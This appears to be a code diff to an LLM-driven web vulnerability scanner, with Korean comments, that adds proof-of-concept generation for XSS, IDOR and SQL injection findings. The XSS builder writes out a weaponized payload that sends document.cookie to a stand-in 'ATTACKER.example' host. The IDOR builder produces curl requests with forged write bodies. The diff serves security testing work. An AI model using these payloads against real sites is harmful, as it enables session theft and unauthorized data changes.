@@ -44,7 +44,8 @@ from ..detectors.sqli import SQLiDetector
 from ..detectors.xss import XSSDetector
 from ..llm.client import OllamaClient
 from ..recon.auth import build_idor_target
-from .expert_tools import _url_with_param, build_sqli_tools, build_xss_tools
+from .expert_tools import (_url_with_param, _url_with_path_segment,
+                           build_sqli_tools, build_xss_tools)
 
 _CONCLUDE = (
     "\n조사를 마치면 **반드시 conclude(vulnerable, signal, reason)** 를 한 번 호출하라. "
@@ -335,6 +336,108 @@ def _llm_finding(vuln: str, url: str, method: str, param: str, verdict: dict) ->
         ),
         repro_steps=[verdict.get("reason") or f"{vuln} {signal} 판정"],
     )
+
+
+def _xss_complete_poc(target: Any, win_prefix: str | None) -> dict:
+    """멀티에이전트 XSS executed finding 용 완성형 PoC(브라우저 실행). 탐지기(xss.py)와 동형:
+    browser_url(실제 페이로드 든 URL) + weaponized(쿠키 탈취 예시) + 주석. XSS 는 curl 이 아니라
+    '브라우저로 열어야' 실행되므로 complete_poc(type=xss)로 report/html_report 가 전용 렌더한다.
+    win_prefix: executed=true 를 낸 컨텍스트 탈출 접두(없으면 표준 "'> 로 폴백)."""
+    prefix = win_prefix if win_prefix is not None else "\"'>"
+    kind = (getattr(target, "kind", "") or "query")
+    param = getattr(target, "param", "") or ""
+    url = getattr(target, "url", "") or ""
+    demo = prefix + "<img src=x onerror=alert(document.domain)>"          # 가시적 실행(브라우저 alert)
+    weaponized = (prefix + "<img src=x onerror=\"new Image().src="
+                  "'//ATTACKER.example/c?'+encodeURIComponent(document.cookie)\">")  # 쿠키 탈취 예시
+    cp: dict = {"type": "xss", "weaponized": weaponized}
+    if kind in ("query", "") and param:
+        cp["browser_url"] = _url_with_param(url, param, demo)
+        cp["note"] = ("브라우저에서 아래 URL 을 열면 주입 스크립트가 실행됨(실측: window 마커 HIT). "
+                      "완성형 공격은 아래 예시처럼 세션 쿠키를 공격자 서버로 전송한다. "
+                      "(XSS 는 curl 로 실행되지 않으므로 브라우저로 연다.)")
+    elif kind == "path_self":
+        cp["browser_url"] = _url_with_path_segment(url, demo)
+        cp["note"] = ("브라우저에서 아래 URL(경로 주입) 을 열면 실행됨(실측). "
+                      "완성형은 아래 예시처럼 쿠키를 탈취한다.")
+    else:
+        # 헤더·쿠키·폼(POST) 채널: 클릭 가능한 URL 로는 재현 불가 → 채널·페이로드 명시.
+        cp["browser_url"] = url
+        ch = {"header": "요청 헤더", "cookie": "쿠키 값", "form": "POST 폼 필드",
+              "form_body": "POST 본문"}.get(kind, f"'{kind}' 채널")
+        cp["note"] = (f"{ch} '{param}' 에 아래 페이로드를 실어 {url} 를 로드하면 실행됨(실측). "
+                      f"재현 페이로드: {demo} — 브라우저 채널 주입 필요(curl 로는 실행 안 됨).")
+    return cp
+
+
+def _attach_xss_poc(findings_x: list, target: Any) -> None:
+    """멀티에이전트 XSS executed finding 에 완성형 PoC 를 부착(이미 있으면·탐지기 발견이면 건너뜀).
+    탐지기 경로(xss.py)는 생성 시 complete_poc 를 싣지만, scaffold/llm-probe 판정으로 만들어진
+    finding 은 안 실어 report 가 빈-param 제네릭 curl(`?entry=`)로 떨어졌다 — 그 갭을 메운다."""
+    for f in findings_x:
+        if getattr(f, "vuln_type", "") != "xss":
+            continue
+        if f.signal not in ("executed", "reflected-executed"):   # 파싱-only·near-miss 제외
+            continue
+        ev = getattr(f, "evidence", None)
+        det = getattr(ev, "detail", None)
+        if not isinstance(det, dict) or det.get("complete_poc"):  # 탐지기 PoC 보존
+            continue
+        verdict = det.get("llm_verdict") or {}
+        sink = verdict.get("_sink") or verdict.get("observations") or []
+        win = next((o.get("prefix") for o in sink if o.get("executed")), None)
+        det["complete_poc"] = _xss_complete_poc(target, win)
+
+
+def _idor_poc_auth_flags(ctx: Any) -> str:
+    """공격자 세션을 **플레이스홀더**로 curl 플래그화(실토큰 미노출) — 탐지기(idor.py)와 동형.
+    AuthContext.headers 는 bearer({'Authorization': ...}) 또는 쿠키세션({'Cookie': ...})."""
+    hd = dict(getattr(ctx, "headers", {}) or {}) if ctx is not None else {}
+    if not hd:
+        return ""
+    parts = []
+    for k in hd:
+        if k.lower() == "authorization":
+            parts.append('-H "Authorization: Bearer <ATTACKER_TOKEN>"')
+        elif k.lower() == "cookie":
+            parts.append('-b "<ATTACKER_SESSION_COOKIE>"')
+        else:
+            parts.append(f'-H "{k}: <{k}>"')
+    return " " + " ".join(parts)
+
+
+def _idor_complete_poc(url: str, method: str, ctx: Any, reason: str,
+                       forged_field: str = "", returned: str = "",
+                       anon: bool = False) -> dict:
+    """멀티에이전트 IDOR(_llm_finding) 용 완성형 PoC — 탐지기와 동형(플레이스홀더 세션).
+    write(PUT/POST/PATCH/DELETE)면 method·위조 본문을 반영한다(제네릭 PoC 가 method/본문을 무시하고
+    GET 으로 떨어지던 버그 방지). anon=True(무단쓰기)면 세션 플래그 없이(미인증 재현)."""
+    m = (method or "GET").upper()
+    flags = "" if anon else _idor_poc_auth_flags(ctx)
+    if m in ("PUT", "POST", "PATCH", "DELETE"):
+        import json as _json
+        body = _json.dumps({forged_field: "<FORGED_VALUE>"} if forged_field else {},
+                           ensure_ascii=False)
+        curl = (f'curl -s -X {m}{flags} -H "Content-Type: application/json" '
+                f"-d '{body}' \"{url}\"")
+        return {"type": "body-idor", "curl": curl, "note": reason}
+    cp = {"type": "idor", "curl": f'curl -s{flags} "{url}"', "note": reason}
+    if returned:
+        cp["returned"] = returned[:200]
+    return cp
+
+
+def _idor_finding(url: str, method: str, param: str, verdict: dict, ctx: Any,
+                  reason: str, forged_field: str = "", returned: str = "",
+                  anon: bool = False) -> Finding:
+    """_llm_finding("idor", ...) + 완성형 PoC 부착(세션·method·위조본문 반영). 멀티에이전트 IDOR
+    경로가 complete_poc 없이 제네릭 PoC(세션 없는 GET, write 를 GET 으로)로 떨어지던 갭을 메운다."""
+    f = _llm_finding("idor", url, method, param, verdict)
+    if isinstance(f.evidence.detail, dict) and not f.evidence.detail.get("complete_poc"):
+        f.evidence.detail["complete_poc"] = _idor_complete_poc(
+            url, method, ctx, reason, forged_field=forged_field,
+            returned=returned, anon=anon)
+    return f
 
 
 def _near_miss_finding(vuln: str, url: str, method: str, param: str,
@@ -1414,8 +1517,9 @@ def _vertical_idor_pass(profile: Any, base_url: str, auth: list, admin: Any,
         if sig:
             if verbose:
                 print(f"    [수직IDOR] 취약 ({sig}) {url}")
-            out.append(_llm_finding("idor", url, "GET", "", {
-                "vulnerable": True, "signal": sig, "reason": reason, "source": "atom"}))
+            out.append(_idor_finding(url, "GET", "", {
+                "vulnerable": True, "signal": sig, "reason": reason, "source": "atom"},
+                attacker, reason))
     return out
 
 
@@ -1555,8 +1659,9 @@ def _vertical_write_pass(profile: Any, base_url: str, auth: list, admin: Any,
                       f"확인 후 원복. 상태코드 아닌 실제 쓰기로 확정 → 쓰기 권한검사 누락(BAC). 예: {url}")
             if verbose:
                 print(f"    [무단쓰기IDOR] 취약 ({sig}) PUT {tmpl} (예: {url}) field={field}")
-            out.append(_llm_finding("idor", url, "PUT", field, {
-                "vulnerable": True, "signal": sig, "reason": reason, "source": "atom"}))
+            out.append(_idor_finding(url, "PUT", field, {
+                "vulnerable": True, "signal": sig, "reason": reason, "source": "atom"},
+                attacker, reason, forged_field=field, anon=(sig == "unauth-write")))
     return out
 
 
@@ -1640,8 +1745,9 @@ def _query_idor_pass(profile: Any, attacker: Any, victim: Any, ref_params: list,
             if sig:
                 if verbose:
                     print(f"    판정: 취약 ({sig})")
-                out.append(_llm_finding("idor", vurl, "GET", pname, {
-                    "vulnerable": True, "signal": sig, "reason": reason, "source": "atom"}))
+                out.append(_idor_finding(vurl, "GET", pname, {
+                    "vulnerable": True, "signal": sig, "reason": reason, "source": "atom"},
+                    attacker, reason))
                 continue
             # atom 음성 longtail → scaffold 투표(증거카드+N=3). 시드배터리(_SEED_PROBES["idor"])로
             # attacker/victim/anon/owner 4계정 증거가 이미 완비 → 증거기아 없는 최적 판정 지점.
@@ -1652,9 +1758,9 @@ def _query_idor_pass(profile: Any, attacker: Any, victim: Any, ref_params: list,
             if v["vulnerable"]:
                 if verbose:
                     print(f"    scaffold 판정: 취약 (cross-access) [{v.get('votes')}]")
-                out.append(_llm_finding("idor", vurl, "GET", pname, {
+                out.append(_idor_finding(vurl, "GET", pname, {
                     "vulnerable": True, "signal": v["signal"], "reason": v["reason"],
-                    "source": "llm-scaffold(idor-longtail)"}))
+                    "source": "llm-scaffold(idor-longtail)"}, attacker, v["reason"]))
     return out
 
 
@@ -1675,6 +1781,12 @@ def _attach_sqli_exploit(f: Finding, t: Any, session: Any, advisor: Any,
         d = f.evidence.detail or {}
         if verbose and (d.get("grounded_exploit") or d.get("complete_poc")):
             print("    → 완성형 PoC 부착(UNION 추출/인증우회)")
+        # 완성형(UNION/인증우회) 미부착 시: 실제로 깬 비표준 페이로드를 PoC 에 실어, generic
+        # 폴백(payload_for 의 ' )대신 재현 충실도↑. payload_for 가 직접치환 kind 에서만 사용.
+        if not (d.get("grounded_exploit") or d.get("complete_poc")):
+            win = _winning_payload((d.get("llm_verdict") or {}).get("_sink", []))
+            if win:
+                f.evidence.detail["poc_payload"] = win
     except Exception as exc:  # noqa: BLE001
         if verbose:
             print(f"    [exploit 부착 실패] {str(exc)[:70]}")
@@ -2182,10 +2294,12 @@ def run_multiagent_scan(profile: Any, base_url: str, model: str = "qwen2.5:7b",
                 print(f"\n=== [XSS 전문가] {ip.location} param={t.param} ===")
             raw = build_xss_tools(session, target=t)
             goal = f"반영 지점 {t.url} [{t.param}] 이 XSS 에 취약한지 판정하라."
-            findings.extend(_run_expert(
+            fx = _run_expert(
                 "xss", lambda t=t: XSSDetector().run(session, t), raw, _XSS_DIG, goal,
                 t.url, "GET", t.param, model, 6, dig_quota, verbose,
-                use_detector=use_detector, raw_prompt=_XSS_RAW))
+                use_detector=use_detector, raw_prompt=_XSS_RAW)
+            _attach_xss_poc(fx, t)       # executed XSS 에 완성형 PoC(브라우저 URL+무기화) 부착
+            findings.extend(fx)
 
         # 저장형 XSS(쓰기지점→조회뷰 실행) — 반사형 루프가 못 보는 흐름 공격면(결정론 0-FP 1패스)
         # allow_writes=False 면 저장형·body-IDOR·HPP·수직쓰기 등 **상태를 바꾸는 패스를 전부 스킵**한다.
